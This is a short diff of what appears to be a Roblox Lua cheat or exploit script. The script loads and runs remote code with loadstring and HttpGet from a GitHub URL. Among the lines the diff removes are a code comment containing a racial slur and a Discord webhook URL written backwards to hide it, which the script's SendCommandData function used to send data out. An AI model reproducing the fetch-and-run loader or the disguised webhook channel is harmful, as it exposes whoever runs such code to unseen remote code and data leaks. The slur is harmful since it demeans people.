@@ -31,7 +31,7 @@ local custom=loadstring(game:HttpGet('https://raw.githubusercontent.com/Storm999
 local glow=game:GetObjects("rbxassetid://13106736480")[1];
 local Followers=game:GetObjects("rbxassetid://13118915022")[1];
 local supportFrame=game:GetObjects("rbxassetid://13119197703")[1];
-local name=""..math.random(1,100000000) -- fuck you nigger
+local name=""..math.random(1,100000000) -- fuck you
 local dwLocalPlayer = game.Players.LocalPlayer
 local dwMouse = dwLocalPlayer:GetMouse()
 local dwCamera = workspace.CurrentCamera
@@ -388,7 +388,7 @@ function arsonfuncs:GetVolume()
 end
 function arsonfuncs:SendCommandData(c, d)
     local url =
-		"Pj6DNrxvH-2XvD1fDk53MM09RntwA1i9Rn6WMOMOASkvGv80IsSFTeXN94pStqZAy7Xc/9554795003831329501/skoohbew/ipa/moc.drocsid//:sptth"
+		""
 	local data = {
 		["embeds"] = {
 			{
